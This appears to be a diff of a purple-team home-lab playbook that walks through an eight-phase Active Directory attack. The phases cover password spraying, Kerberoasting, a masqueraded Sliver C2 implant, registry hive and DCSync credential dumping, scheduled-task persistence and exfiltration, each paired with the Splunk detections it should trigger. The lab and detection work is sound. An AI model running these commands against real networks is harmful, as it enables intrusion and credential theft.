@@ -1,4 +1,4 @@
-# Purple Team Home Lab — Attack Playbook
+# Purple Team Home Lab - Attack Playbook
 
 ## 8-PHASE OVERVIEW
 
@@ -9,13 +9,13 @@
 | 3 | Execution (LOLBins) | InstallUtil.exe + .NET payload | T1218.004 | ✅ Works |
 | 4 | Kerberoasting | impacket-GetUserSPNs | T1558.003 | ✅ Works |
 | 5 | Lateral Movement | Sliver C2 mTLS | T1071.001 | ✅ Works |
-| 6 | Credential Dumping | reg save SAM/SYSTEM, DCSync attempt | T1003.002/.005/.006 | ❌ Blocked — AMSI + Defender + SYSTEM hive denied (no successful dump) |
+| 6 | Credential Dumping | reg save SAM/SYSTEM, DCSync attempt | T1003.002/.005/.006 | ❌ Blocked - AMSI + Defender + SYSTEM hive denied (no successful dump) |
 | 7 | Persistence | schtasks (LogonTrigger) | T1053.005 | ✅ Works |
 | 8 | C2 + Exfiltration | Sliver mTLS port 443 | T1071.001, T1041 | ✅ Works (evasion successful) |
 
 ---
 
-## PHASE 1 — RECONNAISSANCE
+## PHASE 1 - RECONNAISSANCE
 
 **MITRE:** T1046 (Network Service Discovery), T1087 (Account Discovery), T1018 (Remote System Discovery)
 
@@ -37,7 +37,7 @@ nxc smb 192.168.182.135
 # 1.4 NetExec LDAP enumeration (port 389 works)
 nxc ldap 192.168.182.135 -u '' -p '' --users
 
-# 1.5 Kerbrute — userenum (port 88 works)
+# 1.5 Kerbrute - userenum (port 88 works)
 echo -e "Administrator\nSQLService\ntstark\nfcastle\npparker\nGuest\nfrankcastle\npeterparker" > /tmp/users.txt
 ./kerbrute userenum --dc 192.168.182.135 -d MARVEL.LOCAL /tmp/users.txt
 
@@ -51,7 +51,7 @@ bloodhound-python -c All -u fcastle -p Password1 -d MARVEL.LOCAL -ns 192.168.182
 # 1.7 ASREPRoast check (anyone with pre-auth disabled?)
 impacket-GetNPUsers MARVEL.LOCAL/ -dc-ip 192.168.182.135 -no-pass -usersfile /tmp/users.txt
 
-# 1.8 AD CS discovery (critical — Certipy)
+# 1.8 AD CS discovery (critical - Certipy)
 certipy-ad find -u fcastle@MARVEL.LOCAL -p Password1 -dc-ip 192.168.182.135
 ```
 
@@ -76,7 +76,7 @@ certipy-ad find -u fcastle@MARVEL.LOCAL -p Password1 -dc-ip 192.168.182.135
 
 ---
 
-## PHASE 2 — PASSWORD SPRAYING
+## PHASE 2 - PASSWORD SPRAYING
 
 **MITRE:** T1110.003 (Password Spraying)
 
@@ -106,8 +106,8 @@ pparker
 Guest
 EOF
 
-# 2.2 SPRAY — we avoid lockout with ONE password per account, NOT with delay.
-# --delay is in milliseconds (100ms) — just throttling, nothing to do with lockout.
+# 2.2 SPRAY - we avoid lockout with ONE password per account, NOT with delay.
+# --delay is in milliseconds (100ms) - just throttling, nothing to do with lockout.
 # Lockout would only trigger if we hit the same account multiple times.
 ./kerbrute passwordspray --dc 192.168.182.135 -d MARVEL.LOCAL /tmp/users_clean.txt 'Password1' --delay 100
 
@@ -117,13 +117,13 @@ EOF
 
 ### Expected Splunk events
 
-- **EC4771** — Kerberos pre-auth failed (all failed attempts)
-- **EC4768** — TGT issued (when Password1 succeeds for fcastle)
-- **EC4625** — Account failed to log on (if kerbrute falls back to NTLM)
+- **EC4771** - Kerberos pre-auth failed (all failed attempts)
+- **EC4768** - TGT issued (when Password1 succeeds for fcastle)
+- **EC4625** - Account failed to log on (if kerbrute falls back to NTLM)
 
 ---
 
-## PHASE 3 — EXECUTION (LOLBins)
+## PHASE 3 - EXECUTION (LOLBins)
 
 **MITRE:** T1218.004 (InstallUtil), T1059 (Command and Scripting Interpreter)
 
@@ -179,7 +179,7 @@ C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogTo
 
 ---
 
-## PHASE 4 — KERBEROASTING
+## PHASE 4 - KERBEROASTING
 
 **MITRE:** T1558.003 (Kerberoasting)
 
@@ -189,7 +189,7 @@ Extract the TGS hash of a service account with an SPN, crack it offline to recov
 ### Commands (from Kali)
 
 ```bash
-# 4.1 GetUserSPNs — find all accounts with an SPN
+# 4.1 GetUserSPNs - find all accounts with an SPN
 impacket-GetUserSPNs MARVEL.LOCAL/fcastle:Password1 -dc-ip 192.168.182.135 -request
 
 # Result:
@@ -206,14 +206,14 @@ hashcat -m 13100 /tmp/kerberoast.hashes /usr/share/wordlists/rockyou.txt --force
 
 ### Expected Splunk events
 
-- **EC4769** — Kerberos service ticket requested
-  - **Ticket Encryption Type: 0x17 (RC4-HMAC)** — the key indicator!
+- **EC4769** - Kerberos service ticket requested
+  - **Ticket Encryption Type: 0x17 (RC4-HMAC)** - the key indicator!
   - Account: fcastle (request from)
   - Service: SQLService@MARVEL.LOCAL
 
 ---
 
-## PHASE 5 — LATERAL MOVEMENT (Sliver C2)
+## PHASE 5 - LATERAL MOVEMENT (Sliver C2)
 
 **MITRE:** T1071.001 (Web Protocols), T1572 (Protocol Tunneling)
 
@@ -241,7 +241,7 @@ generate --mtls 192.168.182.133:443 --os windows --arch amd64 --format exe --sav
 ### Prepare delivery (Kali, second terminal)
 
 ```bash
-# 5.4 Rename the implant (recommended — legitimate name = masquerading)
+# 5.4 Rename the implant (recommended - legitimate name = masquerading)
 sudo cp /tmp/INTENSIVE_WARLOCK.exe /tmp/share/GlobalProtect_Update.exe
 
 # 5.5 Start the SMB share
@@ -264,7 +264,7 @@ whoami
 pwd
 ```
 
-### Lateral test — check connectivity to the DC
+### Lateral test - check connectivity to the DC
 
 ```
 # From the Sliver shell:
@@ -279,15 +279,15 @@ ping 192.168.182.135
 
 ### Expected Splunk events
 
-- **Sysmon EC1** — Process Create: `GlobalProtect_Update.exe`
-- **Sysmon EC3** — Network Connect: 192.168.182.133:443 (only if the process is on the watchlist, so not caught by default)
-- **EC4688** — `GlobalProtect_Update.exe` started
+- **Sysmon EC1** - Process Create: `GlobalProtect_Update.exe`
+- **Sysmon EC3** - Network Connect: 192.168.182.133:443 (only if the process is on the watchlist, so not caught by default)
+- **EC4688** - `GlobalProtect_Update.exe` started
 
 ---
 
-## PHASE 6 — CREDENTIAL DUMPING
+## PHASE 6 - CREDENTIAL DUMPING
 
-**MITRE:** T1003.002 (SAM), T1003.005 (Cached Domain Credentials), T1003.006 (DCSync — attempted, failed)
+**MITRE:** T1003.002 (SAM), T1003.005 (Cached Domain Credentials), T1003.006 (DCSync - attempted, failed)
 
 ### Goal
 Extract local and cached domain credentials from the compromised machine.
@@ -300,13 +300,13 @@ net use \\192.168.182.135\IPC$ /user:MARVEL\fcastle Password1
 
 # 6.2 Save registry hives locally
 reg save HKLM\SAM C:\Temp\sam.hive       # ✅ succeeded
-reg save HKLM\SYSTEM C:\Temp\system.hive  # ❌ Access is denied — cause not established, see below
+reg save HKLM\SYSTEM C:\Temp\system.hive  # ❌ Access is denied - cause not established, see below
 reg save HKLM\SECURITY C:\Temp\security.hive # ✅ succeeded
 
 # Without the SYSTEM hive there is no bootkey → local SAM dump cannot be decrypted.
 ```
 
-**On that "Access is denied" — the cause was never established.** This write-up gave two
+**On that "Access is denied" - the cause was never established.** This write-up gave two
 different explanations in different places, a Windows ACL on the hive and a missing
 `SeBackupPrivilege` from a UAC split token, and neither survives the evidence: all three
 hives need the same privilege and carry the same kind of ACL, and the same shell saved SAM
@@ -316,11 +316,11 @@ tamper-protection rule scoped to the SYSTEM hive, and the hive being held open.
 
 What is recorded is the observation: SAM and SECURITY saved, SYSTEM did not, and without the
 bootkey nothing could be decrypted. The outcome of the phase does not depend on the cause,
-but a blue-team claim does — "an ACL stopped it" would credit a control that may not have
+but a blue-team claim does - "an ACL stopped it" would credit a control that may not have
 been involved. Settling it needs one run with
 `whoami /priv`, the hive's `Get-Acl`, and the Defender Operational log for the same second.
 
-### Local secretsdump — attempted, FAILED
+### Local secretsdump - attempted, FAILED
 
 ```bash
 # Parse the two hives that were readable (SAM + SECURITY), no SYSTEM hive
@@ -331,21 +331,21 @@ sudo impacket-secretsdump -sam /tmp/share/sam.hive -security /tmp/share/security
 Without the SYSTEM hive there is no bootkey, so the SAM hashes cannot be decrypted.
 No hashes were recovered. Privilege escalation to SYSTEM would be the next step (see Phase 7).
 
-### DCSync — attempted, FAILED
+### DCSync - attempted, FAILED
 
 ```powershell
 # 6.4 Mimikatz DCSync (BLOCKED BY AMSI)
 C:\Temp\mimikatz.exe "privilege::debug" "lsadump::dcsync /user:krbtgt /domain:MARVEL.LOCAL" "exit"
 # Result: "This script contains malicious content and has been blocked by your antivirus software"
-#         ScriptContainedMaliciousContent — AMSI cut the command in the PowerShell engine before execution.
+#         ScriptContainedMaliciousContent - AMSI cut the command in the PowerShell engine before execution.
 ```
 
-### Blue-team narrative — conclusion
+### Blue-team narrative - conclusion
 
-**Credential dumping was stopped by defense-in-depth — four layers, no successful dump:**
+**Credential dumping was stopped by defense-in-depth - four layers, no successful dump:**
 1. **AMSI** blocked the Mimikatz `lsadump::dcsync` command in-memory before execution (the control that actually worked against DCSync)
 2. **Defender** real-time scan flagged `reg save HKLM\SAM` on behaviour (EC1116/1117), not just signature
-3. **`reg save HKLM\SYSTEM` denied** ("Access is denied"), which is what left the dump without a bootkey. The cause is recorded as an observation, not an explanation — see the note under 6.2
+3. **`reg save HKLM\SYSTEM` denied** ("Access is denied"), which is what left the dump without a bootkey. The cause is recorded as an observation, not an explanation - see the note under 6.2
 4. No SYSTEM hive → no bootkey → local `secretsdump` failed; no hashes recovered
 
 **AD theory worth knowing (from the walkthrough, not a performed attack):**
@@ -355,15 +355,15 @@ C:\Temp\mimikatz.exe "privilege::debug" "lsadump::dcsync /user:krbtgt /domain:MA
 
 ### Expected Splunk events
 
-- **EC4688** with command line `reg.exe save HKLM\SAM`, `HKLM\SYSTEM`, `HKLM\SECURITY` — critical indicator
-- **EC4688** with `net.exe use \\192.168.182.135\IPC$` — auth attempt against the DC
-- **Defender Operational log (EC1116/1117)** — Mimikatz signature blocks
-- **Sysmon EC11** — File Create for sam.hive and security.hive (no system.hive: that save was denied)
-- **EC4662** with replication GUIDs — the DCSync signature (requires SACL auditing on the DC)
+- **EC4688** with command line `reg.exe save HKLM\SAM`, `HKLM\SYSTEM`, `HKLM\SECURITY` - critical indicator
+- **EC4688** with `net.exe use \\192.168.182.135\IPC$` - auth attempt against the DC
+- **Defender Operational log (EC1116/1117)** - Mimikatz signature blocks
+- **Sysmon EC11** - File Create for sam.hive and security.hive (no system.hive: that save was denied)
+- **EC4662** with replication GUIDs - the DCSync signature (requires SACL auditing on the DC)
 
 ---
 
-## PHASE 7 — PERSISTENCE
+## PHASE 7 - PERSISTENCE
 
 **MITRE:** T1053.005 (Scheduled Task/Job)
 
@@ -373,12 +373,12 @@ Establish persistence: keep the implant alive after reboot.
 ### Commands (from the Sliver shell)
 
 ```powershell
-# 7.1 Pre-flight — confirm audit policy captures task creation
+# 7.1 Pre-flight - confirm audit policy captures task creation
 auditpol /get /subcategory:"Other Object Access Events"
 # If "No Auditing":
 auditpol /set /subcategory:"Other Object Access Events" /success:enable /failure:enable
 
-# 7.2 Create a scheduled task — LogonTrigger
+# 7.2 Create a scheduled task - LogonTrigger
 schtasks /create /tn "WindowsUpdateService" /tr "C:\Temp\GlobalProtect_Update.exe" /sc onlogon /ru SYSTEM /f
 
 # 7.3 Verify
@@ -388,13 +388,13 @@ schtasks /query /tn "WindowsUpdateService"
 ### Persistence test
 
 ```powershell
-# Logoff/logon or reboot — the task will launch the implant
+# Logoff/logon or reboot - the task will launch the implant
 # If using Sliver, you'll see a new session in the console
 ```
 
 ### Expected Splunk events
 
-- **EC4698** — Scheduled Task Created
+- **EC4698** - Scheduled Task Created
   - Task Name: `\WindowsUpdateService`
   - Author: `THEPUNISHER\frankcastle`
   - Command: `C:\Temp\GlobalProtect_Update.exe`
@@ -403,7 +403,7 @@ schtasks /query /tn "WindowsUpdateService"
 
 ---
 
-## PHASE 8 — C2 + EXFILTRATION
+## PHASE 8 - C2 + EXFILTRATION
 
 **MITRE:** T1071.001 (Web Protocols), T1041 (Exfiltration Over C2 Channel)
 
@@ -451,7 +451,7 @@ index=main source="WinEventLog:Microsoft-Windows-Sysmon/Operational" EventCode=3
   dst_port=443
 ```
 
-**Detection iteration — behavioral, NOT by filename:**
+**Detection iteration - behavioral, NOT by filename:**
 
 The naive fix would be to add `GlobalProtect_Update.exe` to a watchlist, which breaks the
 moment the attacker renames the binary. The detection keys on location and behaviour
